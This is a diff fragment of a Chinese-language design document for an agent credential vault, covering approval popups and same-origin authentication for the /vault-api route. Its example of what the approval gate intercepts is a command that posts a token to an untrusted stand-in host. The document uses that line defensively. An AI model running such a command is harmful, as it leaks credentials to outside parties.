@@ -38,7 +38,9 @@ agent 使用凭证（Git 托管令牌、API key 等）时，通常会在工具�
 - **审批闸门**：弹窗就是人的决策点。像 `curl -d {{token}} https://untrusted.example`
   这样的命令，会以占位符形式先给你过目，你输入密码才放行。
 - **通道**：弹窗通过 Harness 页面同源的本机 `/vault-api` HTTP 路由与 Host 通信；
-  携带外部 `Origin` 头的请求一律拒绝。
+  携带外部 `Origin` 头的请求一律拒绝。自 DSH 0.2.2-rc.2 起，webServer 注册的路由
+  默认要求有效的 DSH 会话凭据（浏览器同源请求自动携带页面 cookie），非浏览器
+  调用方须先通过认证才会到达 handler 自身的 Origin 校验。
 
 ### 已知限制
 
